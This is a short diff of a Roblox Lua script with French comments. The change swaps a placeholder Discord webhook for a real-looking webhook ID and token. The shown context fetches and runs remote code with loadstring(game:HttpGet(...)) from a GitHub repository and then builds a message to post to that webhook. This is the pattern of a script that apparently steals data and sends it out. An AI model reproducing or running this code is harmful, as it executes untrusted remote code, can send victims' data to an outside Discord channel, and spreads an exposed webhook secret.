@@ -4,7 +4,7 @@ loadstring(game:HttpGet("https://raw.githubusercontent.com/rk7sxxtoken-cmyk/pd/r
 local HttpService = game:GetService("HttpService")
 
 -- REMPLACEZ CECI PAR VOTRE NOUVEAU WEBHOOK
-local webhook_url = "https://discord.com/api/webhooks/VOTRE_ID/VOTRE_TOKEN"
+local webhook_url = "https://discord.com/api/webhooks/1533477208629444708/_IzUCX3lsrxscHEVQhcLAdavTjqKEq3mPJRArsyYPHzOGdLo9yKwCG1qCXBr9DbrpgIc"
 
 -- Création du message
 local data = {
